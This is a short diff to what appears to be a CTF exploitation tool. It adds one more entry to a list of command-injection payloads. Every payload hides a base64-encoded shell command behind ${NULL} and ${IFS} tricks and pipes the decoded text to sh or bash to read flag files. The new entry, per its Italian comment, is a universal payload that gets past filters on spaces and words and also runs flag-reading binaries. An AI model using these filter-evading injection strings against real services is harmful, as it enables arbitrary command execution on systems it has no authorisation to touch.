@@ -799,6 +799,9 @@ _CMDI_PAYLOADS = [
     "ech${NULL}o${IFS}" + base64.b64encode(b"cat /flag* 2>/dev/null").decode()
     + "|base64${IFS}-d|sh",
     "ech${NULL}o${IFS}" + base64.b64encode(b"cat /flag.txt").decode() + "|base64${IFS}-d|bash",
+    # universale completo: esegue _READ_FLAG (file E binari getflag/readflag) via b64|sh,
+    # resiste a filtri su spazi/parole. Un solo payload copre il caso piu' generale.
+    "ech${NULL}o${IFS}" + base64.b64encode(_READ_FLAG.encode()).decode() + "|base64${IFS}-d|sh",
 ]
 
 # --- Logica di business + gate comuni (POW, bot-URL): generali per CTF "a logica" ---
